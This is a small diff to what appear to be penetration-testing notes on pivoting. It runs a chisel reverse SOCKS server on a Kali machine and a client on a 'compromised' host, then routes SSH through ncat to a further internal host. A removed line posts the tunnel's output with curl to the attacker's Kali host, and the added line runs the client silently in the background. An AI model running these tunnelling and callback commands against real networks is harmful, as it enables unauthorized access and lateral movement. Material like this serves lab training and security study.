@@ -75,9 +75,10 @@ kali@kali:~$ chisel server --port 8080 --reverse
 
 //in host_b,compromised; connect server and output all into the server port
 
-chisel client kali_IP:8080 R:socks &> /tmp/output; curl --data @/tmp/output http://kali:8080/
+chisel client kali_IP:8080 R:socks > /dev/null 2<&1 &
 
 //use ncat to force traffic, and the proxy will go port 1080 not 8080, if you use 'ss', you will see it listening
+//change etc/proxychain.conf to 1080
 
 ssh -o ProxyCommand='ncat --proxy-type socks5 --proxy 127.0.0.1:1080 %h %p' host_c  user@host_c
 ```
